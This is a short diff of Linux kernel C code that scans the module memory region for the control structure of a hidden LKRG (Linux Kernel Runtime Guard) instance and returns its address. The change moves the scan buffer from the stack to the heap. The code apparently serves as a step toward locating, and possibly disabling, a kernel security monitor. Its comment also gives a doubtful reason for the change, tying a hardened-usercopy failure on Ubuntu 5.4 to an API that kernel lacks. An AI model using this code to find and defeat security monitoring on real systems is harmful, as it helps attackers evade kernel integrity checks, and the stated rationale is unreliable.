@@ -78,39 +78,50 @@ static notrace bool ctrl_ok(struct lkrg_ctrl_conf *ctrl)
     return true;
 }
 
-static notrace struct lkrg_ctrl_conf *lkrg_scan_module_memory(void)
+notrace noinline
+static struct lkrg_ctrl_conf *lkrg_scan_module_memory(void)
 {
     unsigned long addr;
-    struct lkrg_ctrl_conf buf;
+    struct lkrg_ctrl_conf *buf;
     struct lkrg_ctrl_conf *found = NULL;
     int candidates = 0;
 
-    for (addr = MODULES_VADDR; addr + sizeof(buf) <= MODULES_END; addr += PAGE_SIZE) {
-        if (copy_from_kernel_nofault(&buf, (void *)addr, sizeof(buf)) != 0)
+    /* HARDENED_USERCOPY (Ubuntu 5.4): probe_kernel_read() with a stack
+     * destination fails the object-size check when called from a
+     * noinline-uncertain frame. Heap-allocate the scan buffer. */
+    buf = kmalloc(sizeof(*buf), GFP_KERNEL);
+    if (!buf)
+        return NULL;
+
+    for (addr = MODULES_VADDR; addr + sizeof(*buf) <= MODULES_END; addr += PAGE_SIZE) {
+        if (copy_from_kernel_nofault(buf, (void *)addr, sizeof(*buf)) != 0)
             continue;
 
-        if (!ctrl_ok(&buf))
+        if (!ctrl_ok(buf))
             continue;
 
-        if (buf.p_hide_lkrg != 1)
+        if (buf->p_hide_lkrg != 1)
             continue;
 
-        if (!buf.p_umh_validate && !buf.p_pint_validate && !buf.p_pcfi_validate)
+        if (!buf->p_umh_validate && !buf->p_pint_validate && !buf->p_pcfi_validate)
             continue;
 
-        if (buf.p_interval < 5 || buf.p_interval > 1800)
+        if (buf->p_interval < 5 || buf->p_interval > 1800)
             continue;
 
-        if (buf.p_log_level > 4)
+        if (buf->p_log_level > 4)
             continue;
 
         candidates++;
         found = (struct lkrg_ctrl_conf *)addr;
 
-        if (candidates > 1)
+        if (candidates > 1) {
+            kfree(buf);
             return NULL;
+        }
     }
 
+    kfree(buf);
     return found;
 }
 
